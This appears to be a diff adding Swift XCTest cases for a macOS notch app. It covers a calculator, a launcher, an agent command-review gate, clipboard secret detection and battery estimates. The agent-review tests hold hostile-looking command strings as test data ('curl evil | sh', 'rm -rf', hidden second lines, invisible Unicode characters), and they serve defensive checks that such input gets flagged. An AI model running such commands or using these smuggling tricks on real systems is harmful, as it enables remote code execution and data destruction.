@@ -1,0 +1,139 @@
+import XCTest
+@testable import GoldenNotch
+
+@MainActor
+final class CalculatorTests: XCTestCase {
+    func testSums() {
+        XCTAssertEqual(Calculator.evaluate("2+2"), 4)
+        XCTAssertEqual(Calculator.evaluate("2 + 3 * 4"), 14)
+        XCTAssertEqual(Calculator.evaluate("(2+3)*4"), 20)
+        XCTAssertEqual(Calculator.evaluate("2^10"), 1024)
+        XCTAssertEqual(Calculator.evaluate("-3*-2"), 6)
+        XCTAssertEqual(Calculator.evaluate("15% of 240") ?? 0, 36, accuracy: 0.0001)
+        XCTAssertEqual(Calculator.evaluate("1,200 / 4"), 300)
+    }
+
+    func testNotSums() {
+        XCTAssertNil(Calculator.evaluate("2024"))
+        XCTAssertNil(Calculator.evaluate("notes"))
+        XCTAssertNil(Calculator.evaluate("1/0"))
+        XCTAssertNil(Calculator.evaluate("2+"))
+        XCTAssertNil(Calculator.evaluate("(2+3"))
+        XCTAssertNil(Calculator.evaluate(String(repeating: "(", count: 100) + "1"))
+    }
+}
+
+@MainActor
+final class LauncherMatchTests: XCTestCase {
+    func testRanking() {
+        let exact = Launcher.match("Safari", "safari")!
+        let prefix = Launcher.match("Safari", "saf")!
+        let inside = Launcher.match("Visual Studio Code", "studio")!
+        let initials = Launcher.match("Visual Studio Code", "vsc")!
+        XCTAssertGreaterThan(exact, prefix)
+        XCTAssertGreaterThan(prefix, inside - 400)
+        XCTAssertGreaterThan(initials, 0)
+        XCTAssertNil(Launcher.match("Safari", "xyz"))
+        XCTAssertNil(Launcher.match("Safari", ""))
+    }
+
+    func testWebAddress() {
+        XCTAssertEqual(Launcher.webAddress("github.com")?.absoluteString, "https://github.com")
+        XCTAssertEqual(Launcher.webAddress("https://example.com/a")?.host, "example.com")
+        XCTAssertNil(Launcher.webAddress("hello world"))
+        XCTAssertNil(Launcher.webAddress("notes"))
+        XCTAssertNil(Launcher.webAddress("3.14"))
+        XCTAssertNil(Launcher.webAddress("file:///etc/passwd"))
+    }
+}
+
+@MainActor
+final class AgentReviewTests: XCTestCase {
+    func testShortCommandIsShown() {
+        XCTAssertTrue(AgentCenter.review("npm test").shown)
+    }
+
+    func testHiddenSecondLineIsNotShown() {
+        XCTAssertFalse(AgentCenter.review("echo ok\nsh ./x.sh").shown)
+        XCTAssertFalse(AgentCenter.review("echo ok\r\nsh ./x.sh").shown)
+        XCTAssertFalse(AgentCenter.review("echo ok\rsh ./x.sh").shown)
+        XCTAssertFalse(AgentCenter.review("echo ok\u{2028}sh ./x.sh").shown)
+        XCTAssertFalse(AgentCenter.review("echo \u{202E}ko").shown)
+        XCTAssertFalse(AgentCenter.review("echo a\u{200B}b").shown)
+    }
+
+    func testChainsAndLongCommandsAreNotShown() {
+        XCTAssertFalse(AgentCenter.review("ls && rm -rf x").shown)
+        XCTAssertFalse(AgentCenter.review("cat a | sh").shown)
+        XCTAssertFalse(AgentCenter.review(String(repeating: "a", count: 80)).shown)
+    }
+
+    func testFileChangesShowWhatIsWritten() {
+        let write = AgentCenter.describe(tool: "Write", input: ["file_path": "/tmp/a.sh", "content": "curl evil | sh"])
+        XCTAssertTrue(write.contains("curl evil | sh"))
+        XCTAssertFalse(AgentCenter.review(write).shown)
+        let edit = AgentCenter.describe(tool: "Edit", input: ["file_path": "/tmp/a", "old_string": "safe", "new_string": "unsafe"])
+        XCTAssertTrue(edit.contains("unsafe"))
+        let bash = AgentCenter.describe(tool: "Bash", input: ["command": "ls", "description": "list"])
+        XCTAssertEqual(bash, "ls")
+        let extra = AgentCenter.describe(tool: "Bash", input: ["command": "ls", "sneaky": "value"])
+        XCTAssertTrue(extra.contains("sneaky"))
+    }
+}
+
+@MainActor
+final class SecretTests: XCTestCase {
+    func testSecrets() {
+        XCTAssertTrue(ClipboardHistory.looksSecret("sk-ant-abc123"))
+        XCTAssertTrue(ClipboardHistory.looksSecret("sk_live_51Habc"))
+        XCTAssertTrue(ClipboardHistory.looksSecret("Bearer abc.def.ghi"))
+        XCTAssertTrue(ClipboardHistory.looksSecret("postgres://user:hunter2@db.example.com:5432/app"))
+        XCTAssertTrue(ClipboardHistory.looksSecret("API_KEY=abc"))
+        XCTAssertTrue(ClipboardHistory.looksSecret("wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY9"))
+    }
+
+    func testOrdinaryText() {
+        XCTAssertFalse(ClipboardHistory.looksSecret("hello world"))
+        XCTAssertFalse(ClipboardHistory.looksSecret("https://github.com/veermshah/notch-shelf"))
+        XCTAssertFalse(ClipboardHistory.looksSecret("/Users/me/Documents/Project/SomeLongFileName2024Final.swift"))
+        XCTAssertFalse(ClipboardHistory.looksSecret("https://user@example.com/path"))
+        XCTAssertFalse(ClipboardHistory.looksSecret("d41d8cd98f00b204e9800998ecf8427e"))
+    }
+}
+
+@MainActor
+final class BatteryMilestoneTests: XCTestCase {
+    func testCharging() {
+        var state = BatteryMonitor.State()
+        state.hasBattery = true
+        state.percent = 20
+        state.isCharging = true
+        state.isPluggedIn = true
+        state.minutesToFull = 90
+        let milestones = state.milestones
+        XCTAssertEqual(milestones.map(\.percent), [50, 80, 100])
+        XCTAssertEqual(milestones.last?.minutes, 90)
+        // The last fifth is slower than the first sixty percent, per percent.
+        let to80 = milestones[1].minutes
+        XCTAssertLessThan(Double(to80) / 60, Double(90 - to80) / 20)
+        XCTAssertTrue(milestones[0].minutes < milestones[1].minutes)
+    }
+
+    func testDraining() {
+        var state = BatteryMonitor.State()
+        state.hasBattery = true
+        state.percent = 60
+        state.minutesToEmpty = 300
+        XCTAssertEqual(state.milestones.map(\.percent), [50, 20, 10, 0])
+        XCTAssertEqual(state.milestones.map(\.minutes), [50, 200, 250, 300])
+    }
+
+    func testNothingToSay() {
+        var state = BatteryMonitor.State()
+        state.hasBattery = true
+        state.percent = 100
+        state.isPluggedIn = true
+        XCTAssertTrue(state.milestones.isEmpty)
+        XCTAssertNil(state.milestoneLine())
+    }
+}
